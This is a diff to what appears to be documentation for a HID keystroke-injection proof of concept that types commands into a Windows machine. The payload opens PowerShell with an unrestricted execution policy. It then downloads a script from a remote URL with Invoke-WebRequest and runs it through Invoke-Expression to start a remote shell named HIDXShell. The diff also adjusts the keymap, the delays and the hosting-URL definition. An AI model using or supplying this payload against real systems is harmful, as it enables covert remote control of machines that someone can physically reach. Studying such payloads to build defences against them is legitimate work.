@@ -151,20 +151,22 @@ REM       HIDX_Stealth_Link_Remote_Access_PoC_IEX
 REM       Version 1.0
 REM       OS: Windows
 REM       Author: 0iphor13
-REM       Requirements: Firmware Version 3.0, Universal Python Listener, Activated HIDX
+REM       Requirements: Firmware Version 3.0 minimum, Universal Python Listener, Activated HIDX
 
 REM       HID based remote shell, executed via powershell.
 
+REM Define the URL where you hosted your PoC
+DEFINE #URL https://example.com/
+
 REM Define Keymap below
-DUCKY_LANG de
+DUCKY_LANG us
 DELAY 2000
 GUI r
-DELAY 200
-STRINGLN powershell
+DELAY 500
+STRINGLN powershell -executionpolicy unrestricted
 DELAY 1000
 REM Calling HIDX poc via Invoke-Webrequest and execute it via Invoke-Expression
-STRINGLN set-executionpolicy -executionpolicy unrestricted -confirm $false
-STRINGLN iwr -UseBasicParsing -Uri "<URL HERE>" | iex;HIDXShell
+STRINGLN Invoke-WebRequest -UseBasicParsing -Uri "#URL" | iex;HIDXShell
 ```
 
 ## 7. Embedding into an Air-Gap-Ready Payload
